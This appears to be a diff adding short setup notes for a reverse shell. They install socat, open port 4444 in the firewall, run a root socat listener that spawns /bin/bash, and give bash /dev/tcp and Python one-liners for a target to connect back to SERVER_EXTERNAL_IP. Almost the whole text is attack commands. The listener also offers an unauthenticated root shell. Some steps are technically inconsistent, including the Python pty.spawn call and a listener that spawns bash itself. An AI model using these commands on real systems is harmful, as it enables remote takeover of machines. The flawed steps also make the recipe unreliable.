@@ -1,0 +1,16 @@
+sudo apt-get update
+sudo apt-get install -y socat
+
+sudo ufw allow 4444/tcp
+sudo ufw reload
+
+Start the listener:
+sudo socat TCP-LISTEN:4444,reuseaddr,fork EXEC:'/bin/bash',pty,stderr,setsid,sigint,sane
+
+
+From the authorized target:
+bash -i >& /dev/tcp/SERVER_EXTERNAL_IP/4444 0>&1
+Python alternative if /dev/tcp is unavailable:
+python3 -c 'import socket,pty; s=socket.create_connection(("SERVER_EXTERNAL_IP",4444)); pty.spawn(s)'
+Verify the listener:
+sudo ss -lntp | grep ':4444'
